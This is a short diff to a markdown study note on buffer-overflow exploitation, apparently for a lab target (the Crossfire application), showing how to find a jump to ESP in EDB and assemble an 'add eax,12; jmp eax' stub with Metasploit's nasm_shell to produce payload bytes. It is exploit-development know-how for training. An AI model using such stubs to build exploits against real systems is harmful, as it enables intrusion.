@@ -14,3 +14,13 @@
 * Run the attacking payload
 * EDB > Plugín > OpCodeSearcher > Opcode Search > ESP -> EIP
 ![image](https://user-images.githubusercontent.com/55306768/70059691-cbf14d80-1613-11ea-97e5-aa98652a22b7.png)
+
+## Need to jump 12 characters in EAX (for crossfire application)
+* /usr/share/metasploit-framework/tools/exploit/nasm_shell.rb
+* nasm > add eax,12
+* 00000000 83C00C add eax,byte +0xc
+* nasm > jmp eax
+* 00000000 FFE0 jmp eax
+
+Hence need \x83\xc0\x0c\xff\xe0 in payload to jump 12 characters.
+
